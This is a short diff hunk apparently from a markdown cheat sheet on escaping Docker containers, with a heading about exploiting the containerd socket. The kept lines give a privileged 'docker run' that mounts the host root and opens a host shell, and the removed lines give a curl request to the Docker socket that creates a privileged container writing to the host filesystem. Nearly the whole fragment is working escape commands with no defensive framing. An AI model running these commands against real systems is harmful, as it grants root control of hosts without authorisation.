@@ -32,11 +32,6 @@ docker run --rm -it --privileged -v /:/host alpine chroot /host /bin/sh
 
 # If `docker` binary isn't in your container, install it or talk to the API directly:
 apk add docker-cli 2>/dev/null || apt-get install -y docker.io 2>/dev/null
-
-# Or use curl on the UNIX socket:
-curl --unix-socket /var/run/docker.sock -X POST -H 'Content-Type: application/json' \
-  -d '{"Image":"alpine","Cmd":["chroot","/host","/bin/sh","-c","id > /host/tmp/owned"],"HostConfig":{"Binds":["/:/host"],"Privileged":true}}' \
-  http://localhost/containers/create
 ```
 
 ## Exploit — containerd socket
